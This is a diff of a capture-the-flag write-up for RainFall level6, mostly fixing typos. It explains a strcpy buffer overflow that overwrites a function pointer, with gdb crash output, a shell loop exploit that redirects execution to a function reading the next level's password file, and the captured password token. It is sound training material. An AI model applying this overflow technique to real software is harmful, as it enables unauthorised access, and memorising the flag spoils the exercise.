@@ -21,8 +21,8 @@ total 8
 ```
 By looking binary, three functions are defined.
 1. `n()` function calls `system("/bin/cat /home/user/level7/.pass")`
-2. `m()` function outputs a line "Nope" on stdout
-3. `main()` which allocates 64 a 4 bytes, assing `m()` to a function pointer variable, calls `strcpy()` and finally calls function pointer.
+2. `m()` function outputs a line "Nope" on `stdout`
+3. `main()` which allocates 64 a 4 bytes, assign `m()` to a function pointer variable, calls `strcpy()` and finally calls function pointer.
 ```gdb
 level6@RainFall:~$ gdb ./level6
 (gdb) info functions
@@ -87,17 +87,19 @@ End of assembler dump.
 ```
 SECURITY CONSIDERATIONS section on man page of `strcpy` indicates that the `strcpy()` can be misused in a manner which enables to change a running program's functionality through a buffer overflow attack.
 
-By running executable with first argument containing 128 bytes, is seems that the value of fuction pointer is overwritten and program try to call something `0x41414141`.
+By running executable with first argument containing 128 bytes, is seems that the value of function pointer is overwritten and program try to call something `0x41414141`.
 ```gdb
 level6@RainFall:~$ gdb -q ./level6
 Reading symbols from /home/user/level6/level6...(no debugging symbols found)...done.
 (gdb) run $(python -c "print 'A'*128")
 Starting program: /home/user/level6/level6 $(python -c "print 'A'*128")
 
-Program received signal SIGSEGV, Segmentation fault.
+Program received signal `SIGSEGV`, Segmentation fault.
 0x41414141 in ?? ()
 ```
-So, using address of `n()` function as argumet it can be repeated n-times until it lay in right place.
+So, using address of `n()` function as argument it can be repeated n-times until it lay in right place.
+
+Exploit and log on to the next level.
 ```shell
 level6@RainFall:~$ for i in {0..100}; do ./level6 $(python -c "print '\x54\x84\x04\x08'*$i") | grep -v Nope && break; done
 f73dcb7a06f60e3ccc608990b0a046359d42a1a0489ffeefd0d9cb2d7c9cb82d
